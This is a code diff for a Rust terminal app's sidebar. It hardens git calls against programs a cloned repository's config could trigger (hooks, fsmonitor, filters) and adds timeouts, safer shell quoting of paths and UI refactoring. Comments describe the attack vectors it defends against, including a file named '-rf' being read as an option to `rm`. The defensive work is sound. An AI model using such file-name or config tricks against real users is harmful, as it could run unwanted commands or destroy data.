@@ -259,18 +259,97 @@ enum Req {
     GitStage { root: PathBuf, rel: String, stage: bool },
 }
 
-fn git(dir: &Path, args: &[&str]) -> Option<Vec<u8>> {
-    let out = Command::new("git")
+/// Git, kept from running a repository's own programs. The sidebar runs git in whatever folder the focused
+/// pane is in, often a repository just cloned or unpacked: its config may name an fsmonitor, hooks or
+/// signature checks, and a bare repository buried in a clone (its files are plain tracked files) brings its
+/// config along. Settings given here win over the repository's.
+fn git_cmd(dir: &Path) -> Command {
+    let mut c = Command::new("git");
+    c.args(["-c", "core.fsmonitor=false", "-c", "core.hooksPath=/dev/null", "-c", "safe.bareRepository=explicit", "-c", "log.showSignature=false"])
         .arg("-C")
         .arg(dir)
-        .args(args)
         // Never take index.lock: don't fight with git commands the agent runs.
         .env("GIT_OPTIONAL_LOCKS", "0")
         .stdin(Stdio::null())
-        .stderr(Stdio::null())
-        .output()
-        .ok()?;
-    out.status.success().then_some(out.stdout)
+        .stderr(Stdio::null());
+    c
+}
+
+fn git(dir: &Path, args: &[&str]) -> Option<Vec<u8>> {
+    let mut cmd = git_cmd(dir);
+    let (sub, rest) = args.split_first()?;
+    // status and diff read work-tree files through the clean filters .gitattributes names: those the
+    // repository's own config defines are switched off (the user's own, git-lfs say, stay), and diff runs
+    // no external diff or textconv program.
+    if matches!(*sub, "status" | "diff") {
+        let local = local_filters(dir);
+        cmd.env("GIT_CONFIG_COUNT", local.len().to_string());
+        for (i, key) in local.iter().enumerate() {
+            let off = if std::os::unix::ffi::OsStrExt::as_bytes(key.as_os_str()).ends_with(b".required") { "false" } else { "" };
+            cmd.env(format!("GIT_CONFIG_KEY_{i}"), key).env(format!("GIT_CONFIG_VALUE_{i}"), off);
+        }
+    }
+    cmd.arg(sub);
+    if *sub == "diff" {
+        cmd.args(["--no-ext-diff", "--no-textconv"]);
+    }
+    // A submodule's own work tree is checked by a git inside it, which reads that submodule's config (and
+    // its filters): only a submodule moved to another commit shows.
+    if matches!(*sub, "status" | "diff") {
+        cmd.arg("--ignore-submodules=dirty");
+    }
+    run_for(cmd.args(rest), GIT_TIMEOUT)
+}
+
+/// The longest a sidebar git call may take. Git has no timeout of its own, and one folder can make it wait
+/// forever (a FIFO where `.git/info/exclude` should be): the sidebar thread would stop for good.
+const GIT_TIMEOUT: std::time::Duration = std::time::Duration::from_secs(20);
+
+/// Runs `cmd` and returns its output if it succeeds within `limit`; otherwise kills it.
+fn run_for(cmd: &mut Command, limit: std::time::Duration) -> Option<Vec<u8>> {
+    use std::io::Read;
+    let mut child = cmd.stdout(Stdio::piped()).spawn().ok()?;
+    let mut out = child.stdout.take()?;
+    let reader = std::thread::Builder::new().name("s-term-git-out".into()).spawn(move || {
+        let mut v = Vec::new();
+        let _ = out.read_to_end(&mut v);
+        v
+    });
+    let start = std::time::Instant::now();
+    let mut nap = std::time::Duration::from_micros(500);
+    let status = loop {
+        match child.try_wait() {
+            Ok(Some(st)) => break st,
+            Ok(None) if start.elapsed() < limit => {
+                std::thread::sleep(nap);
+                nap = (nap * 2).min(std::time::Duration::from_millis(20));
+            }
+            _ => {
+                let _ = child.kill();
+                let _ = child.wait();
+                return None; // the reader ends once whatever holds the pipe goes
+            }
+        }
+    };
+    let out = reader.ok()?.join().ok()?;
+    status.success().then_some(out)
+}
+
+/// The filter settings (`filter.<name>.clean`, `smudge`, `process`, `required`) that the repository's own
+/// config sets, or a file it includes.
+fn local_filters(dir: &Path) -> Vec<std::ffi::OsString> {
+    use std::os::unix::ffi::OsStrExt;
+    let args = ["config", "--includes", "--show-scope", "--name-only", "-z", "--get-regexp", r"^filter\..*\.(clean|smudge|process|required)$"];
+    // (`git config` exits 1 when nothing matches: the output is read either way.)
+    let out = run_for(git_cmd(dir).args(args), GIT_TIMEOUT).unwrap_or_default();
+    let mut parts = out.split(|&b| b == 0);
+    let mut keys = vec![];
+    while let (Some(scope), Some(key)) = (parts.next(), parts.next()) {
+        if !matches!(scope, b"global" | b"system") && !key.is_empty() {
+            keys.push(std::ffi::OsStr::from_bytes(key).to_os_string());
+        }
+    }
+    keys
 }
 
 fn nul_split(raw: &[u8]) -> Vec<String> {
@@ -432,7 +511,7 @@ fn author_color(name: &str) -> Color32 {
 fn initials(name: &str) -> String {
     let mut it = name.split_whitespace().filter_map(|w| w.chars().next());
     let a = it.next().unwrap_or('?');
-    match it.last() {
+    match it.next_back() {
         Some(b) => format!("{}{}", a.to_uppercase(), b.to_uppercase()),
         None => a.to_uppercase().collect(),
     }
@@ -653,6 +732,8 @@ pub enum UiAction {
     History(u64, crate::history::Op),
     /// Go to a pane (and its tab): in this window (None) or in another S-term window (its pid).
     FocusPane(Option<u32>, crate::pane::PaneId),
+    /// Answer the question an agent in this window waits on: pick this option of its menu.
+    Answer(crate::pane::PaneId, crate::ctl::Menu, usize),
 }
 
 pub struct Sidebar {
@@ -684,6 +765,8 @@ pub struct Sidebar {
     /// Folders the Explorer showed before each "up", most recent last ("down" returns to them).
     up_stack: Vec<PathBuf>,
     watched_root: Option<PathBuf>,
+    /// The snapshot this frame's panel shows, taken in `begin`.
+    shown: Option<Arc<Snapshot>>,
     last_follow: Instant,
     tx: Sender<Req>,
     snap: Arc<Mutex<Option<Arc<Snapshot>>>>,
@@ -702,7 +785,7 @@ pub struct Sidebar {
     /// File being dragged out of the panel (towards a pane).
     dragging: Option<PathBuf>,
     pub usage: crate::usage::Usage,
-    usage_ui: crate::usage_ui::UsageUi,
+    pub usage_ui: crate::usage_ui::UsageUi,
     /// The AI CLIs in S-term's panes, this window's first, for the AI view (kept up to date by the app).
     pub agents: Vec<crate::usage_ui::AgentPane>,
     /// The focused pane, for the AI view's agent list.
@@ -743,10 +826,38 @@ pub fn pick_folder(title: &str, slot: Arc<Mutex<Option<PathBuf>>>) {
     });
 }
 
-/// Shell-safe-ish path for typing into a prompt.
+/// A path as one shell word, for typing into a prompt: nothing in it acts as a key or as shell syntax.
 pub fn quote(p: &str) -> String {
-    if p.chars().any(|c| c.is_whitespace() || "'\"$`\\()&;|<>*?".contains(c)) {
-        format!("'{}'", p.replace('\'', "'\\''"))
+    if p.chars().any(char::is_control) {
+        // ANSI-C quoting (bash, zsh): each control character as an escape, so none reaches the line
+        // editor as a key (a name may hold ^A, ESC or CR, and the shell would act on them).
+        let mut q = String::from("$'");
+        for c in p.chars() {
+            match c {
+                '\\' | '\'' => {
+                    q.push('\\');
+                    q.push(c);
+                }
+                c if c.is_control() => c.encode_utf8(&mut [0; 4]).bytes().for_each(|b| q.push_str(&format!("\\x{b:02x}"))),
+                c => q.push(c),
+            }
+        }
+        q.push('\'');
+        q
+    } else if p.is_empty() || !p.chars().enumerate().all(|(i, c)| c.is_alphanumeric() || "_-./:@+,".contains(c) || (i > 0 && "=%".contains(c))) {
+        // Single quotes, closed around each `'` and `\` to write them escaped outside: bash and zsh read
+        // nothing inside single quotes, but fish reads `\'` and `\\` there. Everything else (`~`, `{a,b}`,
+        // `!`, `[`, `#`, `=` and `%` at the start) is quoted too: each of them expands in some shell.
+        let mut q = String::from("'");
+        for c in p.chars() {
+            match c {
+                '\'' => q.push_str("'\\''"),
+                '\\' => q.push_str("'\\\\'"),
+                c => q.push(c),
+            }
+        }
+        q.push('\'');
+        q
     } else {
         p.to_string()
     }
@@ -823,7 +934,8 @@ impl Sidebar {
                         }
                         Ok(Req::GitStage { root, rel, stage }) => {
                             let args: &[&str] = if stage { &["add", "--", &rel] } else { &["restore", "--staged", "--", &rel] };
-                            let _ = Command::new("git").arg("-C").arg(&root).args(args).stdin(Stdio::null()).stdout(Stdio::null()).stderr(Stdio::null()).status();
+                            // The user's own `git add`: the repository's filters run, as they would in the shell.
+                            let _ = run_for(git_cmd(&root).args(args), GIT_TIMEOUT);
                             // Fall through to immediately rebuild the snapshot so the UI reflects the change.
                         }
                         Err(RecvTimeoutError::Timeout) => {}
@@ -861,6 +973,7 @@ impl Sidebar {
             cwd: None,
             up_stack: Vec::new(),
             watched_root: None,
+            shown: None,
             last_follow: Instant::now() - Duration::from_secs(10),
             tx,
             snap,
@@ -924,7 +1037,15 @@ impl Sidebar {
         self.usage_ui.demo = Some(data);
     }
 
-    /// Latest git/files snapshot of the followed folder (also used by the status bar).
+    /// What an agent's conversation has cost so far, from the usage snapshot `snap` (or screenshot mode's samples).
+    pub fn agent_cost(&self, snap: Option<&crate::usage::Snapshot>, a: &crate::usage_ui::AgentPane) -> Option<String> {
+        match &self.usage_ui.demo {
+            Some(d) => crate::usage_ui::cost_in(d, a),
+            None => crate::usage_ui::cost_in(&snap?.agents, a),
+        }
+    }
+
+    /// Latest git/files snapshot of the followed folder (also used by the stage head's Changes count).
     pub fn snapshot(&self) -> Option<Arc<Snapshot>> {
         lock(&self.snap).clone().filter(|s| Some(&s.dir) == self.watching.as_ref())
     }
@@ -1072,7 +1193,10 @@ impl Sidebar {
     /// Path to type into the terminal: relative to the followed folder when possible.
     fn insert_text(base: &Path, abs: &Path) -> String {
         let p = abs.strip_prefix(base).map(|p| p.to_path_buf()).unwrap_or_else(|_| abs.to_path_buf());
-        format!("{} ", quote(&p.to_string_lossy()))
+        let p = p.to_string_lossy();
+        // A name starting with `-` would be read as an option (`rm -rf`): `./-rf` is the same file.
+        let p = if p.starts_with('-') { format!("./{p}") } else { p.into_owned() };
+        format!("{} ", quote(&p))
     }
 
     fn path_menu(ui: &mut egui::Ui, base: &Path, abs: &Path, actions: &mut Vec<UiAction>) {
@@ -1092,157 +1216,150 @@ impl Sidebar {
 
     // ------------------------------------------------------------------------------- panel UI
 
-    /// The panel. `runs` is what each Launchpad launcher's pane is doing; `hist` is the History.
-    pub fn show(&mut self, ctx: &egui::Context, theme: &Theme, cfg: &mut crate::config::Config, runs: &crate::launchpad::Statuses, hist: &crate::history::History) -> Vec<UiAction> {
-        let mut actions = Vec::new();
-        // Set again below by whichever field has the keyboard.
+    /// Every frame, before the panel's contents and whether or not a layout shows them: a file the worker loaded for the
+    /// viewer, the chip of a file being dragged, the settings the panel follows, and a new project's tree starting
+    /// collapsed. `typing` is set again by whichever of the panel's fields has the keyboard.
+    pub fn begin(&mut self, ctx: &egui::Context, theme: &Theme, cfg: &crate::config::Config) {
         self.typing = false;
         self.launchpad.typing = false;
-        let loaded = lock(&self.loaded_view).take();
-        if let Some(v) = loaded {
-            self.set_view(v);
-        }
+        self.take_loaded();
         self.drag_chip(ctx, theme);
         self.sync_settings(cfg);
-        let snap = self.snapshot();
-        if let Some(s) = &snap {
+        self.shown = self.snapshot();
+        if let Some(s) = &self.shown {
             if self.watched_root.as_ref() != Some(&s.root) {
                 // New project: start with a collapsed tree.
                 self.watched_root = Some(s.root.clone());
                 self.expanded.clear();
             }
         }
+    }
 
-        egui::SidePanel::left("s-term-sidebar")
-            .resizable(true)
-            .default_width(340.0)
-            .width_range(240.0..=900.0)
-            .show_separator_line(false)
-            // No fill: the panel sits on the same backdrop as the title bar and rail, so there are
-            // no hard edges where they meet. A soft divider fades in from both ends on its right.
-            .frame(egui::Frame::none().inner_margin(egui::Margin { left: 12.0, right: 12.0, top: 10.0, bottom: 8.0 }))
-            .show_animated(ctx, self.open, |ui| {
-                let edge = ui.max_rect() + egui::Margin { left: 12.0, right: 12.0, top: 10.0, bottom: 8.0 };
-                crate::glass::fade_line_v(ui.painter(), edge.max.x - 0.5, edge.min.y + 8.0, edge.max.y - 8.0, theme.border);
-                let (title, count) = match self.tab {
-                    Tab::Changes => ("SOURCE CONTROL", snap.as_ref().and_then(|s| s.git.as_ref()).map(|g| g.changes.len())),
-                    Tab::Files => ("EXPLORER", None),
-                    Tab::Launch => ("LAUNCHPAD", Some(runs.values().filter(|s| s.busy()).count())),
-                    Tab::History => ("HISTORY", None),
-                    Tab::Ai => ("AI USAGE", None),
-                };
-                ui.horizontal(|ui| {
-                    ui.label(RichText::new(title).size(11.0).strong().color(theme.muted));
-                    if let Some(n) = count.filter(|&n| n > 0) {
-                        ui.label(RichText::new(format!(" {n} ")).size(10.5).color(theme.bar).background_color(theme.accent));
-                    }
-                    ui.with_layout(egui::Layout::right_to_left(egui::Align::Center), |ui| {
-                        if crate::icons::button(ui, crate::icons::Icon::Close, 22.0, theme.muted, theme.header, false, Id::new("s-term-sb-close"))
-                            .on_hover_text("Hide panel (Ctrl+Shift+B)")
-                            .clicked()
-                        {
-                            self.open = false;
-                        }
-                        if self.tab == Tab::Files {
-                            let top = snap.as_ref().map(|s| s.root.clone());
-                            let can_up = top.as_ref().is_some_and(|t| t.parent().is_some());
-                            let tip = match top.as_ref().and_then(|t| t.parent()) {
-                                Some(p) => format!("Up to {}  ·  cd in the terminal to come back", p.display()),
-                                None => "Already at the top".into(),
-                            };
-                            let color = if can_up { theme.muted } else { theme.muted.gamma_multiply(0.4) };
-                            if crate::icons::button(ui, crate::icons::Icon::ArrowUp, 22.0, color, theme.header, false, Id::new("s-term-sb-up"))
-                                .on_hover_text(tip)
-                                .clicked()
-                                && can_up
-                            {
-                                self.go_up();
-                            }
-                            let can_down = !self.up_stack.is_empty();
-                            let tip = match self.up_stack.last() {
-                                Some(p) => format!("Back to {}", p.display()),
-                                None => "Already at the terminal's folder".into(),
-                            };
-                            let color = if can_down { theme.muted } else { theme.muted.gamma_multiply(0.4) };
-                            if crate::icons::button(ui, crate::icons::Icon::ArrowDown, 22.0, color, theme.header, false, Id::new("s-term-sb-down"))
-                                .on_hover_text(tip)
-                                .clicked()
-                            {
-                                self.go_down();
-                            }
-                        }
-                        if self.tab == Tab::History
-                            && !hist.entries.is_empty()
-                            && crate::icons::button(ui, crate::icons::Icon::Trash, 22.0, theme.muted, theme.header, self.history_ui.confirm_clear, Id::new("s-term-sb-hist-clear"))
-                                .on_hover_text("Clear history")
-                                .clicked()
-                        {
-                            self.history_ui.confirm_clear = !self.history_ui.confirm_clear;
-                        }
-                        if self.tab == Tab::Launch
-                            && crate::icons::button(ui, crate::icons::Icon::Plus, 22.0, theme.muted, theme.header, self.launchpad.editing_new(), Id::new("s-term-sb-launch-add"))
-                                .on_hover_text("New launcher")
-                                .clicked()
-                        {
-                            if self.launchpad.editing_new() {
-                                self.launchpad.close_editor();
-                            } else {
-                                self.launchpad.new_draft(self.cwd.as_deref());
-                            }
-                        }
-                        if self.tab == Tab::Files
-                            && crate::icons::button(ui, crate::icons::Icon::Plus, 22.0, theme.muted, theme.header, self.adding.is_some(), Id::new("s-term-sb-add"))
-                                .on_hover_text("Add a folder to the Explorer")
-                                .clicked()
-                        {
-                            self.adding = if self.adding.is_some() { None } else { Some(String::new()) };
-                            self.adding_focus = self.adding.is_some();
-                        }
-                    });
-                });
-                ui.add_space(8.0);
-
-                if self.tab == Tab::Ai {
-                    let usage = self.usage.snapshot();
-                    egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| {
-                        if let Some(a) = crate::usage_ui::tab(ui, theme, usage.as_deref(), &mut self.usage_ui, cfg, &self.agents, self.focused_pane) {
-                            actions.push(UiAction::FocusPane(a.window, a.pane));
-                        }
-                    });
-                    return;
+    /// The panel's contents in `ui`: the view's heading and its buttons, then the view (`Tab`). `runs` is what each
+    /// Launchpad launcher's pane is doing; `hist` is the History. Clicks that the app carries out go to `actions`.
+    pub fn panel_ui(&mut self, ui: &mut egui::Ui, theme: &Theme, cfg: &mut crate::config::Config, runs: &crate::launchpad::Statuses, hist: &crate::history::History, actions: &mut Vec<UiAction>) {
+        let snap = self.shown.clone();
+        let (title, count) = match self.tab {
+            Tab::Changes => ("SOURCE CONTROL", snap.as_ref().and_then(|s| s.git.as_ref()).map(|g| g.changes.len())),
+            Tab::Files => ("EXPLORER", None),
+            Tab::Launch => ("LAUNCHPAD", Some(runs.values().filter(|s| s.busy()).count())),
+            Tab::History => ("HISTORY", None),
+            Tab::Ai => ("AI USAGE", None),
+        };
+        ui.horizontal(|ui| {
+            ui.label(RichText::new(title).size(11.0).strong().color(theme.muted));
+            if let Some(n) = count.filter(|&n| n > 0) {
+                ui.label(RichText::new(format!(" {n} ")).size(10.5).color(theme.bar).background_color(theme.accent));
+            }
+            ui.with_layout(egui::Layout::right_to_left(egui::Align::Center), |ui| {
+                if crate::icons::button(ui, crate::icons::Icon::Close, 22.0, theme.muted, theme.header, false, Id::new("s-term-sb-close"))
+                    .on_hover_text("Hide panel (Ctrl+Shift+B)")
+                    .clicked()
+                {
+                    self.open = false;
                 }
                 if self.tab == Tab::Files {
-                    self.files(ui, theme, snap.as_deref(), cfg, &mut actions);
-                    return;
+                    let top = snap.as_ref().map(|s| s.root.clone());
+                    let can_up = top.as_ref().is_some_and(|t| t.parent().is_some());
+                    let tip = match top.as_ref().and_then(|t| t.parent()) {
+                        Some(p) => format!("Up to {}  ·  cd in the terminal to come back", p.display()),
+                        None => "Already at the top".into(),
+                    };
+                    let color = if can_up { theme.muted } else { theme.muted.gamma_multiply(0.4) };
+                    if crate::icons::button(ui, crate::icons::Icon::ArrowUp, 22.0, color, theme.header, false, Id::new("s-term-sb-up"))
+                        .on_hover_text(tip)
+                        .clicked()
+                        && can_up
+                    {
+                        self.go_up();
+                    }
+                    let can_down = !self.up_stack.is_empty();
+                    let tip = match self.up_stack.last() {
+                        Some(p) => format!("Back to {}", p.display()),
+                        None => "Already at the terminal's folder".into(),
+                    };
+                    let color = if can_down { theme.muted } else { theme.muted.gamma_multiply(0.4) };
+                    if crate::icons::button(ui, crate::icons::Icon::ArrowDown, 22.0, color, theme.header, false, Id::new("s-term-sb-down"))
+                        .on_hover_text(tip)
+                        .clicked()
+                    {
+                        self.go_down();
+                    }
                 }
-                if self.tab == Tab::Launch {
-                    let cwd = self.cwd.clone();
-                    egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| {
-                        crate::launchpad::panel(ui, theme, &mut self.launchpad, cfg, runs, cwd.as_deref(), &mut actions);
-                    });
-                    return;
+                if self.tab == Tab::History
+                    && !hist.entries.is_empty()
+                    && crate::icons::button(ui, crate::icons::Icon::Trash, 22.0, theme.muted, theme.header, self.history_ui.confirm_clear, Id::new("s-term-sb-hist-clear"))
+                        .on_hover_text("Clear history")
+                        .clicked()
+                {
+                    self.history_ui.confirm_clear = !self.history_ui.confirm_clear;
                 }
-                if self.tab == Tab::History {
-                    egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| {
-                        crate::history::panel(ui, theme, &mut self.history_ui, hist, &mut actions);
-                    });
-                    return;
+                if self.tab == Tab::Launch
+                    && crate::icons::button(ui, crate::icons::Icon::Plus, 22.0, theme.muted, theme.header, self.launchpad.editing_new(), Id::new("s-term-sb-launch-add"))
+                        .on_hover_text("New launcher")
+                        .clicked()
+                {
+                    if self.launchpad.editing_new() {
+                        self.launchpad.close_editor();
+                    } else {
+                        self.launchpad.new_draft(self.cwd.as_deref());
+                    }
                 }
-                let Some(snap) = snap else {
-                    ui.add_space(20.0);
-                    ui.vertical_centered(|ui| ui.label(RichText::new("Loading…").color(theme.muted)));
-                    return;
-                };
-                self.header(ui, theme, &snap);
-                ui.add_space(10.0);
-                egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| self.changes(ui, theme, &snap, &mut actions));
+                if self.tab == Tab::Files
+                    && crate::icons::button(ui, crate::icons::Icon::Plus, 22.0, theme.muted, theme.header, self.adding.is_some(), Id::new("s-term-sb-add"))
+                        .on_hover_text("Add a folder to the Explorer")
+                        .clicked()
+                {
+                    self.adding = if self.adding.is_some() { None } else { Some(String::new()) };
+                    self.adding_focus = self.adding.is_some();
+                }
             });
-        // After the rows had their chance to report the drop: clear a drag whose row vanished
-        // (panel closed, folder collapsed) so the chip doesn't stick to the pointer.
+        });
+        ui.add_space(8.0);
+
+        if self.tab == Tab::Ai {
+            let usage = self.usage.snapshot();
+            egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| {
+                match crate::usage_ui::tab(ui, theme, usage.as_deref(), &mut self.usage_ui, cfg, &self.agents, self.focused_pane) {
+                    Some(crate::usage_ui::Pick::Go(a)) => actions.push(UiAction::FocusPane(a.window, a.pane)),
+                    None => {}
+                }
+            });
+            return;
+        }
+        if self.tab == Tab::Files {
+            self.files(ui, theme, snap.as_deref(), cfg, actions);
+            return;
+        }
+        if self.tab == Tab::Launch {
+            let cwd = self.cwd.clone();
+            egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| {
+                crate::launchpad::panel(ui, theme, &mut self.launchpad, cfg, runs, cwd.as_deref(), actions);
+            });
+            return;
+        }
+        if self.tab == Tab::History {
+            egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| {
+                crate::history::panel(ui, theme, &mut self.history_ui, hist, actions);
+            });
+            return;
+        }
+        let Some(snap) = snap else {
+            ui.add_space(20.0);
+            ui.vertical_centered(|ui| ui.label(RichText::new("Loading…").color(theme.muted)));
+            return;
+        };
+        self.header(ui, theme, &snap);
+        ui.add_space(10.0);
+        egui::ScrollArea::vertical().auto_shrink(false).show(ui, |ui| self.changes(ui, theme, &snap, actions));
+    }
+
+    /// Every frame, after the panel's contents: clears a drag whose row vanished (panel closed, folder collapsed), now
+    /// that the rows had their chance to report the drop, so the chip doesn't stick to the pointer.
+    pub fn end(&mut self, ctx: &egui::Context) {
         if self.dragging.is_some() && !ctx.input(|i| i.pointer.any_down()) {
             self.dragging = None;
         }
-        actions
     }
 
     /// Project card: folder icon, name, branch chip, path.
@@ -1326,7 +1443,8 @@ impl Sidebar {
             ui.add_space(12.0);
             ui.vertical_centered(|ui| ui.label(RichText::new("✓ Working tree clean").color(c32(theme.palette[2]))));
         }
-        let font = FontId::monospace(12.5);
+        // Names in the interface's face; the badges, counts and ages stay monospace, as figures.
+        let font = FontId::proportional(13.0);
         let small = FontId::monospace(11.0);
         let mut open = None;
         let mut stage_req: Option<(String, bool)> = None;
@@ -1360,8 +1478,14 @@ impl Sidebar {
                 }
 
                 let text_clip = p.with_clip_rect(Rect::from_min_max(r.min, pos2(x - 4.0, r.max.y)));
-                let nr = text_clip.text(pos2(badge.max.x + 8.0, r.center().y), Align2::LEFT_CENTER, &name, font.clone(), Color32::WHITE);
-                text_clip.text(pos2(nr.max.x + 6.0, r.center().y), Align2::LEFT_CENTER, &dir, small.clone(), theme.muted);
+                // The name keeps what room there is, cut with "…"; its folder takes what is left, losing its start.
+                let room = x - 4.0 - (badge.max.x + 8.0);
+                let name = s_style::chrome::elide_title(p, &name, &font, room);
+                let nr = text_clip.text(pos2(badge.max.x + 8.0, r.center().y), Align2::LEFT_CENTER, name, font.clone(), theme.text);
+                if !dir.is_empty() && x - 4.0 - (nr.max.x + 6.0) > 24.0 {
+                    let dir = s_style::chrome::elide_title(p, &format!("/{dir}"), &small, x - 4.0 - (nr.max.x + 6.0));
+                    text_clip.text(pos2(nr.max.x + 6.0, r.center().y), Align2::LEFT_CENTER, dir.strip_prefix('/').unwrap_or(&dir), small.clone(), theme.muted);
+                }
                 if recent > 0.0 {
                     p.circle_filled(pos2(r.min.x + 2.0, r.center().y), 2.5, theme.accent.gamma_multiply(recent));
                 }
@@ -1449,9 +1573,11 @@ impl Sidebar {
         let top = r.min.y + 11.0;
         let bottom = r.min.y + 27.0;
         let wr = p.text(pos2(r.max.x - 6.0, top), Align2::RIGHT_CENTER, short_age(&c.when), small.clone(), theme.muted);
-        p.with_clip_rect(Rect::from_min_max(r.min, pos2(wr.min.x - 6.0, r.max.y)))
-            .text(pos2(x, top), Align2::LEFT_CENTER, &c.subject, FontId::monospace(12.0), Color32::from_gray(225));
-        let ar = p.text(pos2(x, bottom), Align2::LEFT_CENTER, &c.author, small.clone(), col);
+        // The subject is prose: the interface's face, cut with "…" before the age.
+        let font = FontId::proportional(13.0);
+        let subject = s_style::chrome::elide_title(&p, &c.subject, &font, wr.min.x - 8.0 - x);
+        p.with_clip_rect(Rect::from_min_max(r.min, pos2(wr.min.x - 6.0, r.max.y))).text(pos2(x, top), Align2::LEFT_CENTER, subject, font, theme.text);
+        let ar = p.text(pos2(x, bottom), Align2::LEFT_CENTER, &c.author, FontId::proportional(11.5), col);
         let mut tail = format!("  {}", c.hash);
         if !c.coauthors.is_empty() {
             let names: Vec<&str> = c.coauthors.iter().map(|a| a.split(" <").next().unwrap_or(a)).collect();
@@ -1495,8 +1621,10 @@ impl Sidebar {
             }
             return;
         };
-        let font = FontId::monospace(12.5);
-        let small = FontId::monospace(11.0);
+        // Names in the interface's face and ink, as Roster sets every row; the icon and git's colours say what each is.
+        let font = FontId::proportional(13.0);
+        let small = FontId::proportional(11.5);
+        let mut shown = 0;
         for e in entries {
             let is_open = e.is_dir && cx.expanded.contains(&e.path);
             let git = snap.git.as_ref();
@@ -1504,6 +1632,7 @@ impl Sidebar {
             if ignored && cx.hide_ignored {
                 continue;
             }
+            shown += 1;
             let kind = git.and_then(|g| g.by_path.get(&e.path).copied());
             // A folder is "dirty" if anything inside it changed.
             let dirty_dir = e.is_dir && git.is_some_and(|g| g.by_path.keys().any(|p| p.starts_with(&e.path)));
@@ -1513,7 +1642,7 @@ impl Sidebar {
             let resp = Self::row(ui, theme, Id::new(("s-term-tree", &e.path)), |p, r| {
                 let x = r.min.x + 8.0 + depth as f32 * 14.0;
                 let y = r.center().y;
-                let mut color = if e.is_dir { theme.accent2 } else { Color32::from_gray(215) };
+                let mut color = theme.text;
                 if let Some(k) = kind {
                     color = k.color(theme);
                 } else if dirty_dir {
@@ -1566,6 +1695,10 @@ impl Sidebar {
                 Self::tree(ui, cx, &e.path, depth + 1);
             }
         }
+        if let Some(note) = empty_note(entries.len(), shown).filter(|_| depth == 0) {
+            ui.add_space(18.0);
+            ui.vertical_centered(|ui| ui.label(RichText::new(note).size(12.5).color(theme.ink.secondary)));
+        }
     }
 
     /// The Files tab: the followed project on top, then one section per extra folder,
@@ -1603,7 +1736,7 @@ impl Sidebar {
                         let (ir, _) = ui.allocate_exact_size(vec2(14.0, 18.0), Sense::hover());
                         crate::icons::draw(ui.painter(), crate::icons::Icon::Search, crate::icons::center_rect(ir.center(), 12.0), theme.muted);
                         let fw = (ui.available_width() - if self.filter.is_empty() { 4.0 } else { 22.0 }).max(40.0);
-                        let resp = ui.add(egui::TextEdit::singleline(&mut self.filter).id(Id::new("s-term-files-filter")).hint_text("Filter files…").frame(false).desired_width(fw).font(FontId::monospace(12.0)));
+                        let resp = ui.add(egui::TextEdit::singleline(&mut self.filter).id(Id::new("s-term-files-filter")).hint_text("Filter files…").frame(false).desired_width(fw).font(FontId::proportional(13.0)));
                         self.typing |= ui.memory(|m| m.has_focus(resp.id));
                         if resp.has_focus() && ui.input(|i| i.key_pressed(egui::Key::Escape)) {
                             self.filter.clear();
@@ -1636,8 +1769,8 @@ impl Sidebar {
                         ui.add_space(12.0);
                         ui.vertical_centered(|ui| ui.label(RichText::new("No matching files").color(theme.muted)));
                     }
-                    let font = FontId::monospace(12.0);
-                    let small = FontId::monospace(10.5);
+                    let font = FontId::proportional(13.0);
+                    let small = FontId::proportional(11.5);
                     for (path, rel) in hits {
                         let (dir, name) = match rel.rsplit_once('/') {
                             Some((d, n)) => (format!("{d}/"), n.to_string()),
@@ -1646,7 +1779,7 @@ impl Sidebar {
                         let resp = Self::row(ui, theme, Id::new(("s-term-flt", path)), |p, r| {
                             let (icon, ic) = file_icon(path, false, false, theme);
                             crate::icons::draw(p, icon, crate::icons::center_rect(pos2(r.min.x + 12.0, r.center().y), 13.0), ic);
-                            let nr = p.text(pos2(r.min.x + 24.0, r.center().y), Align2::LEFT_CENTER, &name, font.clone(), Color32::from_gray(230));
+                            let nr = p.text(pos2(r.min.x + 24.0, r.center().y), Align2::LEFT_CENTER, &name, font.clone(), theme.text);
                             if !dir.is_empty() {
                                 p.text(pos2(nr.max.x + 6.0, r.center().y), Align2::LEFT_CENTER, &dir, small.clone(), theme.muted);
                             }
@@ -1722,10 +1855,8 @@ impl Sidebar {
             }
             let fsnap = extras.iter().find(|s| &s.root == folder);
             let head = self.folder_head(ui, theme, folder, fsnap.map(|s| &**s), collapsed);
-            if head.toggle {
-                if !self.collapsed.remove(folder) {
-                    self.collapsed.insert(folder.clone());
-                }
+            if head.toggle && !self.collapsed.remove(folder) {
+                self.collapsed.insert(folder.clone());
             }
             if head.remove {
                 remove = Some(folder.clone());
@@ -1918,114 +2049,83 @@ impl Sidebar {
 
     // ------------------------------------------------------------------------------ viewer UI
 
-    /// Diff / file viewer floating over the terminal area.
-    pub fn show_viewer(&mut self, ctx: &egui::Context, theme: &Theme, area: Rect) -> Vec<UiAction> {
-        let mut actions = Vec::new();
+    /// Takes a file or diff the worker has loaded for the viewer.
+    pub fn take_loaded(&mut self) {
         let loaded = lock(&self.loaded_view).take();
         if let Some(v) = loaded {
             self.set_view(v);
         }
-        if !self.viewer_active() {
-            return actions;
-        }
-        let mut close = false;
+    }
 
-        egui::Area::new(Id::new("s-term-viewer-backdrop"))
-            .order(egui::Order::Middle)
-            .fixed_pos(area.min)
-            .show(ctx, |ui| {
-                let (r, resp) = ui.allocate_exact_size(area.size(), CLICK);
-                ui.painter().rect_filled(r, 0.0, Color32::from_black_alpha(140));
-                if resp.clicked() {
+    /// The viewer's contents in `ui`, sized by its container: the kind, the title and the buttons, then the file, diff,
+    /// image or Markdown. Clicks the app carries out go to `actions`. Returns true when it asks to be closed.
+    pub fn viewer_ui(&mut self, ui: &mut egui::Ui, theme: &Theme, actions: &mut Vec<UiAction>) -> bool {
+        let mut close = false;
+        let Some(v) = &self.viewer else {
+            ui.centered_and_justified(|ui| ui.label(RichText::new("Loading…").color(theme.muted)));
+            return false;
+        };
+        ui.horizontal(|ui| {
+            let kind = if v.is_diff { "DIFF" } else if v.image.is_some() { "IMAGE" } else { "FILE" };
+            // What it is, quietly, then its name in the theme's ink (white vanished on a light theme).
+            ui.label(RichText::new(kind).size(11.0).strong().color(theme.ink.tertiary));
